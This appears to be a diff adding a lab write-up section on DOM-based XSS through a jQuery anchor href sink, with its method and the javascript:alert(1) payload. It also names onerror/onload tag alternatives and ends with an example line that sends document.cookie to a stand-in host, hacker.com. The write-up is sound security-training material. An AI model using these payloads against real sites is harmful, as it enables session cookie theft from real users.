@@ -107,3 +107,27 @@ Explanation:
 Key Takeaway:
 
 · Context matters. If <script> is blocked or doesn't work (due to innerHTML), use alternative HTML tags like <svg onload=...> or <img src=x onerror=...> to execute JavaScript.
+
+
+## 🧪 Lab 5: DOM XSS in jQuery anchor href attribute sink using location.search source
+
+**Concept:** 
+The application uses jQuery to read the URL parameter (`returnPath`) and inserts it directly into the `href` attribute of an anchor (`<a>`) tag. Because the `href` attribute accepts the `javascript:` pseudo-protocol, we can inject JavaScript code that executes when the link is clicked.
+
+**Methodology:**
+1.  Found the "Submit feedback" page and observed the `returnPath` parameter in the URL.
+2.  Analyzed how the "Back" link was generated and found it was using the `returnPath` value.
+3.  Crafted a payload using the `javascript:` protocol since `<script>` and `<img>` tags won't execute inside an `href` attribute.
+
+**Payload Used:**
+```text
+javascript:alert(1)
+
+Result:
+
+· The payload was inserted into the link: <a href="javascript:alert(1)">Back</a>.
+· Clicking the "Back" link executed the JavaScript and displayed the alert, solving the lab.
+
+Real-World Impact:
+
+· Attackers can use payloads like javascript:fetch('https://hacker.com?c='+document.cookie) to steal session cookies when a user clicks the link.
